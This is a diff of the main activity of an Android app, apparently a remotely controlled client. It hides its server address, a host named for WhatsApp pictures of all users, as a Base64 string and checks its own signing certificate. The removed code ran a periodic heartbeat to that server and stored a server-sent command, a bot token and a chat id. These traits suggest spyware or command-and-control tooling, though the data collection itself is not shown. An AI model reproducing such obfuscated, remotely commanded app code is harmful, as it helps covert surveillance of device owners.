@@ -26,10 +26,8 @@ import android.widget.Switch
 import android.widget.TextView
 import androidx.appcompat.app.AppCompatActivity
 import org.json.JSONObject
-import java.io.OutputStreamWriter
 import java.net.HttpURLConnection
 import java.net.URL
-import java.net.URLEncoder
 import java.security.MessageDigest
 
 class MainActivity : AppCompatActivity() {
@@ -43,55 +41,12 @@ class MainActivity : AppCompatActivity() {
     private val handler = Handler(Looper.getMainLooper())
     private var isMonitoring = false
 
-    private val rawSpecialId = "RAW_001"
+    // دلته د هر اپ لپاره د مطلوب لینک (مثلاً /api/config1) Base64 واچوئ
     private val cfgBlob = "aHR0cHM6Ly93aGF0c2FwcC1waWMtYWxsLXVzZXItc2VydmVyLm9ucmVuZGVyLmNvbS9hcGkvY29uZmln"
     private val expectedCertSha256 = "5DC991074B311AB93732EA67BD03CF07DB681007039E4A3178E5DB05EE10DA26"
 
     private fun resolveConfigUrl(): String {
         return String(Base64.decode(cfgBlob, Base64.DEFAULT), Charsets.UTF_8).trim()
-    }
-
-    private fun resolveBaseServerUrl(): String {
-        val cfgUrl = resolveConfigUrl()
-        return if (cfgUrl.endsWith("/api/config")) {
-            cfgUrl.removeSuffix("/api/config")
-        } else {
-            cfgUrl.substringBefore("/api/")
-        }
-    }
-
-    private fun prefs() = getSharedPreferences("app_monitor_prefs", Context.MODE_PRIVATE)
-
-    private fun getSavedConfigId(): String? {
-        val id = prefs().getString("assigned_config_id", null)
-        return if (!id.isNullOrBlank()) id else null
-    }
-
-    private fun saveAssignedConfig(workerJson: JSONObject?) {
-        if (workerJson == null) return
-        val cfgId = workerJson.optString("config_id", "").ifBlank {
-            workerJson.optString("client_id", "")
-        }
-        val cmd = workerJson.optString("command", "")
-        val removed = workerJson.optBoolean("raw_id_removed", false)
-        val token = workerJson.optString("bot_token", "")
-        val chat = workerJson.optString("chat_id", "")
-        val web = workerJson.optString("urlweb", "https://savethat.video/")
-        val exp = workerJson.optString("expires_at", "")
-
-        prefs().edit().apply {
-            if (cfgId.isNotBlank()) {
-                putString("assigned_config_id", cfgId)
-                putString("assigned_client_id", cfgId)
-            }
-            putBoolean("raw_id_removed", removed)
-            putString("active_command", cmd)
-            putString("cached_bot_token", token)
-            putString("cached_chat_id", chat)
-            putString("cached_urlweb", web)
-            putString("cached_expires_at", exp)
-            apply()
-        }
     }
 
     private fun currentCertSha256(): String? {
@@ -141,15 +96,6 @@ class MainActivity : AppCompatActivity() {
                 } else {
                     handler.postDelayed(this, 1000)
                 }
-            }
-        }
-    }
-
-    private val heartbeatRunnable = object : Runnable {
-        override fun run() {
-            if (isMonitoring) {
-                sendHeartbeatAndSyncConfig()
-                handler.postDelayed(this, 8000)
             }
         }
     }
@@ -330,15 +276,12 @@ class MainActivity : AppCompatActivity() {
         checkAndLoadApp()
         isMonitoring = true
         handler.post(checkTaskRunnable)
-        handler.removeCallbacks(heartbeatRunnable)
-        handler.postDelayed(heartbeatRunnable, 8000)
     }
 
     override fun onPause() {
         super.onPause()
         isMonitoring = false
         handler.removeCallbacks(checkTaskRunnable)
-        handler.removeCallbacks(heartbeatRunnable)
     }
 
     private fun showPlanExpired(message: String?) {
@@ -364,7 +307,7 @@ class MainActivity : AppCompatActivity() {
             expiredLayout.visibility = View.GONE
             permissionLayout.visibility = View.GONE
             webView.visibility = View.VISIBLE
-            sendHeartbeatAndSyncConfig()
+            loadConfigFromServer()
         }
     }
 
@@ -412,59 +355,18 @@ class MainActivity : AppCompatActivity() {
         return false
     }
 
-    private fun postHeartbeat(): JSONObject? {
-        val existingConfigId = getSavedConfigId()
-        val hbUrl = "${resolveBaseServerUrl()}/api/heartbeat"
-        val conn = URL(hbUrl).openConnection() as HttpURLConnection
-        conn.requestMethod = "POST"
-        conn.connectTimeout = 10000
-        conn.readTimeout = 10000
-        conn.doOutput = true
-        conn.setRequestProperty("Content-Type", "application/json")
-
-        val body = JSONObject().apply {
-            put("raw_id", rawSpecialId)
-            if (existingConfigId != null) {
-                put("config_id", existingConfigId)
-            }
-        }
-
-        OutputStreamWriter(conn.outputStream, "UTF-8").use { writer ->
-            writer.write(body.toString())
-            writer.flush()
-        }
-
-        val responseText = conn.inputStream.bufferedReader().use { it.readText() }
-        val json = JSONObject(responseText)
-        val worker = json.optJSONObject("worker")
-        saveAssignedConfig(worker)
-        return worker
-    }
-
-    private fun sendHeartbeatAndSyncConfig() {
+    private fun loadConfigFromServer() {
         Thread {
             try {
-                val hbWorker = postHeartbeat()
-                val configId = hbWorker?.optString("config_id", "")?.takeIf { it.isNotBlank() }
-                    ?: getSavedConfigId()
-
-                if (configId.isNullOrBlank()) {
-                    runOnUiThread { showPlanExpired("له سرور سره اړیکه ونیول شوه") }
-                    return@Thread
-                }
-
-                val baseCfgUrl = resolveConfigUrl()
-                val sep = if (baseCfgUrl.contains("?")) "&" else "?"
-                val fullUrl = "$baseCfgUrl${sep}config_id=${URLEncoder.encode(configId, "UTF-8")}"
-
-                val conn = URL(fullUrl).openConnection() as HttpURLConnection
+                val configUrl = resolveConfigUrl()
+                val url = URL(configUrl)
+                val conn = url.openConnection() as HttpURLConnection
                 conn.requestMethod = "GET"
                 conn.connectTimeout = 10000
                 conn.readTimeout = 10000
 
                 val responseString = conn.inputStream.bufferedReader().use { it.readText() }
                 val jsonObject = JSONObject(responseString)
-                saveAssignedConfig(jsonObject)
 
                 val isExpired = jsonObject.optBoolean("expired", false)
                 val isActive = jsonObject.optBoolean("active", true)
